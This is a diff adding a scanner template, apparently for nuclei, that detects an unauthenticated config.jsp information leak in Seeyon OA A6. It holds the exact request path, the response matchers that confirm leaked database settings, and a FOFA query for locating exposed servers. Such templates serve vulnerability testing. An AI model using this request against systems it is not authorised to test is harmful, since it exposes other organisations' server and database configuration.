@@ -1,0 +1,19 @@
+id: seeyon-config-disclosure
+info:
+    name: 致远OA A6 config.jsp 敏感信息泄漏漏洞
+    author: xlens
+    severity: high
+    description: |-
+        致远OA A6 config.jsp页面可未授权访问，导致敏感信息泄漏漏洞，攻击者通过漏洞可以获取服务器中的敏感信息
+        fofa: body="yyoa" && app="致远互联-OA"
+    tags: xlens-seed,seeyon-config-disclosure,seeyon,a6,config,disclosure
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/yyoa/ext/trafaxserver/SystemManage/config.jsp'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - "status_code == 200 && \ncontains(response_text, 'DatabaseName=') &&\ncontains(response_text, \"<li>点击确定即可保存您修改的配置信息</li>\")"
